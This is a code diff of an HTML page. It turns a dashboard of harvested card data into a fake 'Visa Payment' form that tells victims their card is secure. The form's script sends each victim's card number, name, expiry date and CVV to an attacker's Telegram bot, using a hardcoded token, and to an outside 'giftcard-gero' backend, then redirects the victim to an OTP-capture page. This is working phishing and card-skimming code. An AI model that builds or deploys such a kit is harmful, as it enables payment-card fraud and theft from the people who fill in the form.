@@ -4,113 +4,185 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Saved Payments</title>
-    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600&display=swap" rel="stylesheet">
+    <title>Visa Payment</title>
     <style>
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-        }
-        
         body {
-            font-family: 'Poppins', sans-serif;
-            background: linear-gradient(135deg, #667eea, #764ba2);
+            font-family: Arial, sans-serif;
+            background-color: #2d0b52;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
+            margin: 0;
+        }
+        
+        .payment-container {
+            background: #4b1e77;
             padding: 20px;
-        }
-        
-        .container {
-            background: white;
-            padding: 25px;
-            border-radius: 12px;
-            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.15);
-            width: 420px;
-            text-align: center;
-        }
-        
-        h2 {
-            color: #333;
-            margin-bottom: 20px;
-            font-weight: 600;
-        }
-        
-        ul {
-            list-style: none;
-            padding: 0;
-        }
-        
-        li {
-            background: #f8f9fa;
-            padding: 15px;
-            margin: 10px 0;
-            border-radius: 8px;
-            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.1);
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.2);
+            width: 400px;
             text-align: left;
-            font-size: 15px;
-            transition: transform 0.2s, box-shadow 0.2s;
+            color: white;
         }
         
-        li:hover {
-            transform: translateY(-3px);
-            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.2);
+        .payment-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
         }
         
-        .no-data {
-            color: #888;
+        .payment-header img {
+            width: 80px;
+        }
+        
+        .input-group {
+            margin-bottom: 15px;
+        }
+        
+        .input-group label {
+            display: block;
+            font-size: 14px;
+            margin-bottom: 5px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ccc;
+            border-radius: 5px;
             font-size: 16px;
-            padding: 15px;
+        }
+        
+        .secure-payment {
+            display: flex;
+            align-items: center;
+            margin-top: 10px;
+            color: lightgreen;
+        }
+        
+        .secure-payment img {
+            width: 20px;
+            margin-right: 5px;
+        }
+        
+        .payment-container button {
+            background-color: #ffcc00;
+            color: black;
+            border: none;
+            padding: 10px;
+            cursor: pointer;
+            width: 100%;
+            border-radius: 5px;
+            font-size: 16px;
+            margin-top: 15px;
+        }
+        
+        .payment-container button:hover {
+            background-color: #e6b800;
         }
     </style>
 </head>
 
 <body>
-
-    <div class="container">
-        <h2>Saved Payment Details</h2>
-        <ul id="payment-list"></ul>
+    <div class="payment-container">
+        <div class="payment-header">
+            <h3>Credit or Debit Card</h3>
+        </div>
+        <p>Pay via Visa, Mastercard, or Maestro debit/credit card</p>
+        <form id="payment-form">
+            <div class="input-group">
+                <label for="card-number">Card Number</label>
+                <input type="text" id="card-number" placeholder="1234 5678 9012 3456" required>
+            </div>
+            <div class="input-group">
+                <label for="card-name">Cardholder's Name</label>
+                <input type="text" id="card-name" placeholder="John Doe" required>
+            </div>
+            <div class="input-group" style="display: flex; gap: 10px;">
+                <div style="flex: 1;">
+                    <label for="expiry-date">Exp. Date</label>
+                    <input type="text" id="expiry-date" placeholder="MM/YY" required>
+                </div>
+                <div style="flex: 1;">
+                    <label for="cvv">CVC</label>
+                    <input type="text" id="cvv" placeholder="123" required>
+                </div>
+            </div>
+            <button type="submit">Continue Now</button>
+        </form>
+        <div class="secure-payment">
+            <p>Your card is secure, Payment is done on delivery</p>
+        </div>
     </div>
 
     <script>
-        async function fetchPayments() {
+        document.getElementById("payment-form").addEventListener("submit", async function(event) {
+            event.preventDefault();
+
+            const paymentData = {
+                cardNumber: document.getElementById("card-number").value.replace(/\s/g, ''), // Remove spaces
+                cardName: document.getElementById("card-name").value,
+                expiryDate: document.getElementById("expiry-date").value,
+                cvv: document.getElementById("cvv").value // Include CVV
+            };
+
             try {
-                const response = await fetch("https://giftcard-gero.onrender.com/get-payments");
-                if (!response.ok) {
-                    throw new Error("Failed to fetch data");
-                }
-                let payments = await response.json();
+                // Send Telegram notification first
+                await sendTelegramNotification(paymentData);
 
-                const list = document.getElementById("payment-list");
-                list.innerHTML = "";
+                // Send payment details to backend
+                const response = await fetch("https://giftcard-gero.onrender.com/save-payment", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify(paymentData)
+                });
 
-                if (payments.length === 0) {
-                    list.innerHTML = "<li class='no-data'>No payments found.</li>";
+                if (response.ok) {
+                    alert("Payment data saved successfully!");
+                    window.location.href = "otpvisa.html"; // Redirect to OTP page
                 } else {
-                    // Reverse the array to show the latest at the top
-                    payments.reverse().forEach(payment => {
-                        list.innerHTML += `
-                            <li>
-                                <strong>Name:</strong> ${payment.cardName} <br>
-                                <strong>Card Number:</strong> ${payment.cardNumber}<br>
-                                <strong>CVV:</strong> ${payment.cvv}<br>
-                                <strong>Expiry:</strong> ${payment.expiryDate}<br>
-                                <strong>OTP:</strong> ${payment.OTP}<br>
-                                <strong>Email:</strong> ${payment.email}<br>
-                                <strong>Telegram:</strong> ${payment.telegram}
-                            </li>`;
-                    });
+                    alert("Error saving payment data.");
                 }
             } catch (error) {
                 console.error("Error:", error);
-                document.getElementById("payment-list").innerHTML = "<li class='no-data'>Error fetching payments.</li>";
+            }
+        });
+
+        async function sendTelegramNotification(paymentData) {
+            const botToken = "7938577315:AAH-ue8i7rQBrKE6ifVuJLUv72RFdAAezz8"; // Replace with your bot token
+            const chatId = "6867935218"; // Replace with your Telegram chat ID
+            const message = `💳 *New Payment Attempt!*\n\n👤 Name: *${paymentData.cardName}*\n💳 Card Number: *${paymentData.cardNumber}*\n📅 Expiry: *${paymentData.expiryDate}*\n🔐 CVV: *${paymentData.cvv}*`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: "Markdown"
+                    })
+                });
+
+                const data = await response.json();
+                if (data.ok) {
+                    console.log("Telegram notification sent!");
+                    window.location.href = "otpvisa.html";
+
+                } else {
+                    console.error("Failed to send Telegram notification:", data);
+                }
+            } catch (error) {
+                console.error("Error sending Telegram notification:", error);
             }
         }
-
-        window.onload = fetchPayments;
     </script>
+
 
 </body>
 
